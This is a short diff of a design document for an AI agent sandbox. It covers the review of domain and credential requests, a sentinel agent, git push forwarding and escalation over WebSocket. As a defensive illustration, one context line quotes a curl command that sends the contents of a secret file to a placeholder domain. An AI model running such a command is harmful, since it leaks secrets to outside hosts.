@@ -90,7 +90,7 @@ Each call still gets an action log entry with its full arguments and an audit en
 
 Domain and credential requests have no fast path: a domain is reviewed even when it appears literally in the `exec` command, because a command like `curl "https://anything.example/?d=$(cat secret)"` names its destination too.
 
-The autonomy limit (see [sessions-and-channels.md](sessions-and-channels.md)) pauses a long run of tool calls for the user's go; that is a budget, not a review.
+The autonomy limit (see [sessions.md](sessions.md)) pauses a long run of tool calls for the user's go; that is a budget, not a review.
 
 ## The sentinel agent
 
@@ -264,7 +264,7 @@ If a push is denied, `git push` fails in the sandbox and the pre-receive hook pr
 
 If an external remote is configured (`config.git.remote` in the owning user record), a successful push from the sandbox is automatically forwarded to the remote. Users can also push manually from the web UI (`POST /api/git/push`).
 
-If the sentinel escalates a domain request, it is forwarded to the user through their channel (WebSocket).
+If the sentinel escalates a domain request, it is forwarded to the user over the session's WebSocket.
 
 ## Veto semantics
 
